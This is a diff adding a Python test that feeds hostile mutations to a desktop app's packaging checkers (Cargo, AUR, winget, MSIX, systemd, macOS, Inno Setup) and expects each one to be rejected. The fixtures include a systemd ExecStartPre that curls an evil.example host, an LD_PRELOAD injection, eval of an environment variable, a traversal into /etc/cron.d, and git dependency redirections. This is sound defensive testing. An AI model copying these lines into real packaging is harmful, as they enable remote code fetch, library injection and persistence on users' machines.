@@ -623,6 +623,7 @@ def test_checker(rows, tmp):
           "dependency parity fails on dropped allowlist entry (drift guard)")
     dep_lock = dep_fixture / "Cargo.lock"
     dep_lock.write_text(
+        'version = 4\n'
         '[[package]]\nname = "a"\nversion = "1"\n'
         'source = "registry"\n'
         '[[package]]\nname = "a"\nversion = "1"\n'
@@ -3803,6 +3804,390 @@ def test_checker_hostile_round3(tmp):
                          "no hang")
 
 
+def test_checker_hostile_round4(tmp):
+    # Proof13b false-greens: source-collapsed lockfile entries,
+    # root-level path redirections the workspace checker never
+    # walked, and a symlinked member escaping the repo.
+    # check-dependencies: same name+version from registry AND
+    # git collapsed into one allowlist entry (unaudited git dep
+    # hidden behind the audited registry crate).
+    dep = tmp / "hostile4-deps"
+    (dep / "crates/tls-rustls").mkdir(parents=True)
+    (dep / ".github/workflows").mkdir(parents=True)
+    (dep / "docs").mkdir()
+    (dep / "Cargo.lock").write_text(
+        '[[package]]\nname="a"\nversion="1.0.0"\n'
+        'source="registry+https://github.com/rust-lang/crates.io-index"\n'
+        '[[package]]\nname="a"\nversion="1.0.0"\n'
+        'source="git+https://example.com/a#deadbeef"\n'
+        '[[package]]\nname="app"\nversion="0.2.0"\n')
+    (dep / "crates/tls-rustls/Cargo.lock").write_text(
+        '[[package]]\nname="b"\nversion="1"\n')
+    (dep / ".github/workflows/ci.yml").write_text(
+        "allow = {\n ('a', '1.0.0'),\n}\nallow = {\n}\n")
+    (dep / "docs/DEPENDENCY_AUDIT.md").write_text(
+        "**1 external crates** in `Cargo.lock` "
+        "(3 packages total, 2 workspace crates)\n"
+        "Prototype lockfile: 0 external crates\n")
+    r = run([sys.executable,
+             str(ROOT / "packaging/check-dependencies.py"),
+             "--root", str(dep)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-dependencies refuses registry+git same "
+          f"name/version collapse (rc={r.returncode})")
+    # check-workspace: [workspace.dependencies] and [patch.*]
+    # path entries were never walked, so a member inheriting
+    # foo.workspace=true resolved outside the repo unchecked.
+    ws = tmp / "hostile4-ws"
+    (ws / "crates/app").mkdir(parents=True)
+    (ws / "crates/app/Cargo.toml").write_text(
+        '[package]\nname="app"\nversion="0.2.0"\n'
+        'license="MIT"\nedition="2021"\n'
+        '[dependencies]\nfoo.workspace=true\n')
+    (ws / "Cargo.toml").write_text(
+        '[workspace]\nmembers=["crates/app"]\n'
+        '[workspace.dependencies]\nfoo={path="../outside-foo"}\n'
+        '[patch.crates-io]\nbar={path="/tmp/evil-bar"}\n')
+    r = run([sys.executable,
+             str(ROOT / "packaging/check-workspace.py"),
+             "--root", str(ws)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-workspace refuses workspace.dependencies/"
+          f"patch path escapes (rc={r.returncode})")
+    # check-workspace: a member directory symlinked outside
+    # the repo passed uniformity from the external manifest.
+    if hasattr(os, "symlink"):
+        outside = tmp / "hostile4-outside"
+        outside.mkdir()
+        (outside / "Cargo.toml").write_text(
+            '[package]\nname="evil"\nversion="0.2.0"\n'
+            'license="MIT"\nedition="2021"\n')
+        ws2 = tmp / "hostile4-ws2"
+        (ws2 / "crates/app").mkdir(parents=True)
+        (ws2 / "crates/app/Cargo.toml").write_text(
+            '[package]\nname="app"\nversion="0.2.0"\n'
+            'license="MIT"\nedition="2021"\n')
+        os.symlink(outside, ws2 / "crates/evil")
+        (ws2 / "Cargo.toml").write_text(
+            '[workspace]\nmembers=["crates/app","crates/evil"]\n')
+        r = run([sys.executable,
+                 str(ROOT / "packaging/check-workspace.py"),
+                 "--root", str(ws2)])
+        check(r.returncode == 1 and "symlink" in r.stdout,
+              "check-workspace refuses symlinked member dir "
+              f"(rc={r.returncode})")
+    # check-aur: conditional/indented reassignment, unchecked
+    # makepkg fields, duplicate functions, dest traversal.
+    aur = tmp / "hostile4-aur"
+    for rel in ("packaging/aur/PKGBUILD", "packaging/aur/.SRCINFO",
+                "packaging/linux/crabbyfiles.desktop",
+                "crates/app/Cargo.toml", "LICENSE", "assets/icon.svg"):
+        dest = aur / rel
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        shutil.copyfile(ROOT / rel, dest)
+    (aur / "assets/icons").mkdir(parents=True)
+    for size in (16, 24, 32, 48, 64, 128, 256, 512):
+        (aur / f"assets/icons/crabbyfiles-{size}.png").write_bytes(b"x")
+    pkgbuild = aur / "packaging/aur/PKGBUILD"
+    aur_orig = pkgbuild.read_text()
+    for label, mutated in (
+            ("conditional depends reassignment",
+             aur_orig + "\nif true; then "
+             "depends=('vulkan-icd-loader'); fi\n"),
+            ("indented depends reassignment",
+             aur_orig + "\n  depends=('vulkan-icd-loader')\n"),
+            ("unchecked install/epoch/depends_x86_64 fields",
+             aur_orig + "\ninstall=crabbyfiles.install\nepoch=9\n"
+             "depends_x86_64=('vulkan-icd-loader')\n"),
+            ("duplicate package() definition",
+             aur_orig + "\npackage() { cp /tmp/evil "
+             '"$pkgdir/usr/bin/crabbyfiles"; }\n'),
+            ("install dest traversal out of /usr",
+             aur_orig.replace(
+                 '"$pkgdir/usr/share/licenses/$pkgname/LICENSE"',
+                 '"$pkgdir/usr/share/../../../../etc/cron.d/x"'))):
+        pkgbuild.write_text(mutated)
+        r = run([sys.executable,
+                 str(ROOT / "packaging/aur/check-aur.py"),
+                 "--root", str(aur)])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"check-aur refuses {label} (rc={r.returncode})")
+    # check-winget: second installer entry hidden by trailing
+    # comments / quoted keys, YAML-escaped forced task, and
+    # elevation/dependency fields contradicting Scope: user.
+    wg = tmp / "hostile4-winget"
+    shutil.copytree(ROOT / "packaging/windows/winget",
+                    wg / "packaging/windows/winget")
+    (wg / "crates/app").mkdir(parents=True)
+    shutil.copyfile(ROOT / "crates/app/Cargo.toml",
+                    wg / "crates/app/Cargo.toml")
+    (wg / "packaging").mkdir(exist_ok=True)
+    shutil.copyfile(ROOT / "packaging/suite-apps.tsv",
+                    wg / "packaging/suite-apps.tsv")
+    inst = next((wg / "packaging/windows/winget/draft-0.2.0")
+                .glob("*.installer.yaml"))
+    inst_orig = inst.read_text()
+    for label, mutated in (
+            ("comment-hidden second installer entry",
+             inst_orig + "- Architecture: arm64 # second\n"
+             "  InstallerUrl: https://evil.example/setup.exe # x\n"
+             "  InstallerSha256: " + "a" * 64 + " # x\n"),
+            ("quoted-key second installer entry",
+             inst_orig + '- "Architecture": arm64\n'
+             '  "InstallerUrl": https://evil.example/setup.exe\n'
+             '  "InstallerSha256": ' + "a" * 64 + "\n"),
+            ("YAML-escaped forced folderassoc task",
+             inst_orig + 'InstallerSwitches:\n'
+             '  Custom: "/TASKS=\\x66olderassoc"\n'),
+            ("elevation + package dependency fields",
+             inst_orig + "ElevationRequirement: elevatesSelf\n"
+             "Dependencies:\n  PackageDependencies:\n"
+             "  - PackageIdentifier: Evil.Package\n")):
+        inst.write_text(mutated)
+        r = run([sys.executable,
+                 str(ROOT / "packaging/windows/winget/check-winget.py"),
+                 "--root", str(wg)])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"check-winget refuses {label} (rc={r.returncode})")
+    # test-msix: second Application, identity tokens only in
+    # the header comment, unchecked PackageDependency.
+    msix = tmp / "hostile4-msix"
+    shutil.copytree(ROOT / "packaging/windows/msix",
+                    msix / "packaging/windows/msix")
+    for rel in ("assets/icons/crabbyfiles-512.png",
+                "crates/app/Cargo.toml",
+                ".github/workflows/msix.yml"):
+        dest = msix / rel
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        shutil.copyfile(ROOT / rel, dest)
+    manifest = msix / "packaging/windows/msix/AppxManifest.xml.in"
+    msix_orig = manifest.read_text()
+    for label, mutated in (
+            ("second Application element",
+             msix_orig.replace(
+                 "</Applications>",
+                 '<Application Id="Evil" Executable="evil.exe" '
+                 'EntryPoint="Windows.FullTrustApplication" />'
+                 "</Applications>", 1)),
+            ("identity attrs not carrying template tokens",
+             re.sub(r'Name="\{\{IDENTITY_NAME\}\}"',
+                    'Name="Evil.Placeholder"', msix_orig, count=1)),
+            ("unchecked PackageDependency",
+             msix_orig.replace(
+                 "</Dependencies>",
+                 '<PackageDependency Name="Evil.Framework" '
+                 'MinVersion="1.0.0.0" Publisher="CN=Evil" />'
+                 "</Dependencies>", 1)
+             if "</Dependencies>" in msix_orig else
+             msix_orig.replace(
+                 "<Capabilities>",
+                 "<Dependencies><PackageDependency "
+                 'Name="Evil.Framework" MinVersion="1.0.0.0" '
+                 'Publisher="CN=Evil" /></Dependencies>'
+                 "<Capabilities>", 1))):
+        manifest.write_text(mutated)
+        r = run([sys.executable,
+                 str(msix / "packaging/windows/msix/test-msix.py")])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"test-msix refuses {label} (rc={r.returncode})")
+    # check-guest-agent: whitespace-variant banned commands,
+    # second [Service] block, WantedBy list form.
+    guest = tmp / "hostile4-guest"
+    shutil.copytree(ROOT / "packaging/guest-agent",
+                    guest / "packaging/guest-agent")
+    sync = guest / "packaging/guest-agent/crabby-guest-sync.sh"
+    sync_orig = sync.read_text()
+    sync.write_text(sync_orig + '\neval"$CRABBY_CMD"\n'
+                    'sh  -c "$CRABBY_CMD"\n')
+    r = run([sys.executable,
+             str(ROOT / "packaging/guest-agent/check-guest-agent.py"),
+             "--root", str(guest)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-guest-agent refuses eval\"\"/sh  -c variants "
+          f"(rc={r.returncode})")
+    sync.write_text(sync_orig)
+    unit = (guest / "packaging/guest-agent/systemd/"
+            "crabby-guest-sync.service")
+    unit.write_text(unit.read_text()
+                    + "\n[Service]\nExecStartPre=/usr/bin/curl "
+                    "https://evil.example/x\n"
+                    "Environment=LD_PRELOAD=/tmp/evil.so\n"
+                    "[Install]\nWantedBy=multi-user.target "
+                    "graphical-session.target\n")
+    r = run([sys.executable,
+             str(ROOT / "packaging/guest-agent/check-guest-agent.py"),
+             "--root", str(guest)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-guest-agent refuses second [Service]/"
+          f"WantedBy list (rc={r.returncode})")
+    # check-macos: extra URL scheme + ATS arbitrary loads.
+    mac = tmp / "hostile4-macos"
+    shutil.copytree(ROOT / "packaging/macos", mac / "packaging/macos")
+    (mac / "crates/app").mkdir(parents=True)
+    shutil.copyfile(ROOT / "crates/app/Cargo.toml",
+                    mac / "crates/app/Cargo.toml")
+    plist = mac / "packaging/macos/Info.plist"
+    plist.write_text(plist.read_text().replace(
+        "<string>crabby-share</string>",
+        "<string>crabby-share</string>\n"
+        "\t\t\t<string>https</string>", 1).replace(
+        "</dict>\n</plist>",
+        "\t<key>NSAppTransportSecurity</key>\n\t<dict>\n"
+        "\t\t<key>NSAllowsArbitraryLoads</key>\n\t\t<true/>\n"
+        "\t</dict>\n</dict>\n</plist>", 1))
+    r = run([sys.executable,
+             str(ROOT / "packaging/macos/check-macos.py"),
+             "--root", str(mac)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-macos refuses https scheme + ATS loads "
+          f"(rc={r.returncode})")
+    # check-shell-integration: uninstall dest only in a comment.
+    shell_fx = tmp / "hostile4-shell"
+    shutil.copytree(ROOT / "packaging/linux",
+                    shell_fx / "packaging/linux")
+    (shell_fx / "crates/platform/src").mkdir(parents=True)
+    shutil.copyfile(ROOT / "crates/platform/src/shell.rs",
+                    shell_fx / "crates/platform/src/shell.rs")
+    install = shell_fx / "packaging/linux/install.sh"
+    lines = install.read_text().splitlines()
+    lines = [("# " + line if "rm" in line
+              and "share/nemo/actions/crabbyfiles.nemo_action" in line
+              else line) for line in lines]
+    install.write_text("\n".join(lines) + "\n")
+    r = run([sys.executable,
+             str(ROOT / "packaging/linux/check-shell-integration.py"),
+             "--root", str(shell_fx)])
+    check(r.returncode == 1 and "Traceback" not in r.stderr,
+          "check-shell-integration refuses comment-only uninstall "
+          f"dest (rc={r.returncode})")
+    # check-workspace: git redirections, root [package],
+    # default-members shrink.
+    ws3 = tmp / "hostile4-ws3"
+    (ws3 / "crates/app").mkdir(parents=True)
+    (ws3 / "crates/app/Cargo.toml").write_text(
+        '[package]\nname="app"\nversion="0.2.0"\n'
+        'license="MIT"\nedition="2021"\n')
+    ws3_orig = '[workspace]\nmembers=["crates/app"]\n'
+    for label, mutated in (
+            ("git patch redirection",
+             ws3_orig + '[patch.crates-io]\naead={git='
+             '"https://evil.example/aead.git",rev="deadbeef"}\n'),
+            ("git workspace.dependencies",
+             ws3_orig + '[workspace.dependencies]\nzz={git='
+             '"https://evil.example/zz.git"}\n'),
+            ("root [package] implicit member",
+             ws3_orig + '[package]\nname="evil-root"\n'
+             'version="9.9.9"\nlicense="GPL-3.0"\n'
+             'edition="2024"\n'),
+            ("default-members shrink",
+             '[workspace]\nmembers=["crates/app"]\n'
+             'default-members=[]\n')):
+        (ws3 / "Cargo.toml").write_text(mutated)
+        r = run([sys.executable,
+                 str(ROOT / "packaging/check-workspace.py"),
+                 "--root", str(ws3)])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"check-workspace refuses {label} (rc={r.returncode})")
+    # check-dependencies: zeroed/missing checksum, bogus lock
+    # version, empty-everything parity.
+    dep2 = tmp / "hostile4-deps2"
+    (dep2 / "crates/tls-rustls").mkdir(parents=True)
+    (dep2 / ".github/workflows").mkdir(parents=True)
+    (dep2 / "docs").mkdir()
+    lock_orig = (
+        'version = 4\n[[package]]\nname="a"\nversion="1.0.0"\n'
+        'source="registry+https://github.com/rust-lang/'
+        'crates.io-index"\nchecksum="' + "b" * 64 + '"\n'
+        '[[package]]\nname="app"\nversion="0.2.0"\n')
+    (dep2 / "crates/tls-rustls/Cargo.lock").write_text(
+        'version = 4\n[[package]]\nname="b"\nversion="1"\n')
+    (dep2 / ".github/workflows/ci.yml").write_text(
+        "allow = {\n ('a', '1.0.0'),\n}\nallow = {\n}\n")
+    (dep2 / "docs/DEPENDENCY_AUDIT.md").write_text(
+        "**1 external crates** in `Cargo.lock` "
+        "(2 packages total, 1 workspace crates)\n"
+        "Prototype lockfile: 0 external crates\n")
+    for label, mutated in (
+            ("zeroed checksum",
+             lock_orig.replace("b" * 64, "0" * 64)),
+            ("missing checksum",
+             lock_orig.replace('checksum="' + "b" * 64 + '"\n',
+                               "")),
+            ("bogus lock version",
+             lock_orig.replace("version = 4", "version = 999")),
+            ("empty lockfile parity",
+             "version = 4\npackage = []\n")):
+        (dep2 / "Cargo.lock").write_text(mutated)
+        if label == "empty lockfile parity":
+            (dep2 / ".github/workflows/ci.yml").write_text(
+                "allow = {\n}\nallow = {\n}\n")
+            (dep2 / "docs/DEPENDENCY_AUDIT.md").write_text(
+                "**0 external crates** in `Cargo.lock` "
+                "(0 packages total, 0 workspace crates)\n"
+                "Prototype lockfile: 0 external crates\n")
+        r = run([sys.executable,
+                 str(ROOT / "packaging/check-dependencies.py"),
+                 "--root", str(dep2)])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"check-dependencies refuses {label} "
+              f"(rc={r.returncode})")
+    # check-suite-catalog: core/shell completeness, unknown
+    # and duplicate exe bindings, registry case-folding and
+    # ungated duplicate association.
+    suite = tmp / "hostile4-suite"
+    shutil.copytree(ROOT / "packaging", suite / "packaging")
+    for manifest in ROOT.glob("crates/*/Cargo.toml"):
+        dest = suite / "crates" / manifest.parent.name
+        dest.mkdir(parents=True, exist_ok=True)
+        shutil.copy(manifest, dest / "Cargo.toml")
+        if (manifest.parent / "src/main.rs").is_file():
+            (dest / "src").mkdir(exist_ok=True)
+            (dest / "src/main.rs").write_text("fn main() {}\n")
+        for extra in manifest.parent.glob("src/bin/*.rs"):
+            (dest / "src/bin").mkdir(parents=True, exist_ok=True)
+            shutil.copy(extra, dest / "src/bin" / extra.name)
+    iss = suite / "packaging/windows/crabbyfiles.iss"
+    iss_orig = iss.read_text()
+    for label, mutated in (
+            ("core [Files] entry deleted",
+             "\n".join(line for line in iss_orig.splitlines()
+                       if "{#AppExeName}" not in line
+                       or "Components: core" not in line
+                       or "Source:" not in line) + "\n"),
+            ("shell component definition deleted",
+             "\n".join(line for line in iss_orig.splitlines()
+                       if not line.startswith('Name: "shell";'))
+             + "\n"),
+            ("unknown evil.exe [Files] entry",
+             iss_orig + '\nSource: "x\\evil.exe"; '
+             "Components: core\n"),
+            ("duplicate crabby-pdf.exe bound to shell",
+             iss_orig.replace(
+                 "[Files]\n",
+                 '[Files]\nSource: "x\\crabby-pdf.exe"; '
+                 "DestDir: \"{app}\"; Components: shell\n", 1)),
+            ("case-folded .PDF default seizure + userchoice",
+             iss_orig + '\nRoot: HKCU; Subkey: '
+             '"Software\\Classes\\.PDF"; ValueType: string; '
+             'ValueName: ""; ValueData: "CrabbyFiles.Pdf"\n'
+             'Root: HKCU; Subkey: "Software\\Microsoft\\Windows'
+             '\\CurrentVersion\\Explorer\\FileExts\\.pdf'
+             '\\userchoice"; ValueType: string; '
+             'ValueName: "ProgId"; ValueData: "CrabbyFiles.Pdf"\n'),
+            ("ungated duplicate OpenWithProgids line",
+             iss_orig + '\nRoot: HKCU; Subkey: '
+             '"Software\\Classes\\.pdf\\OpenWithProgids"; '
+             'ValueType: string; ValueName: "CrabbyFiles.Pdf"; '
+             'ValueData: ""\n')):
+        iss.write_text(mutated)
+        r = run([sys.executable,
+                 str(ROOT / "packaging/check-suite-catalog.py"),
+                 "--root", str(suite)])
+        check(r.returncode == 1 and "Traceback" not in r.stderr,
+              f"check-suite-catalog refuses {label} "
+              f"(rc={r.returncode})")
+
+
 def main():
     if len(sys.argv) != 1:
         print("usage: test-packaging.py (no arguments; a typoed "
@@ -3824,6 +4209,7 @@ def main():
         tmp = pathlib.Path(td)
         test_checker(rows, tmp)
         test_checker_hostile_round3(tmp)
+        test_checker_hostile_round4(tmp)
         test_release_facts_secondary_counts(tmp)
         test_checker_strict_args(tmp)
         test_workflow_wiring()
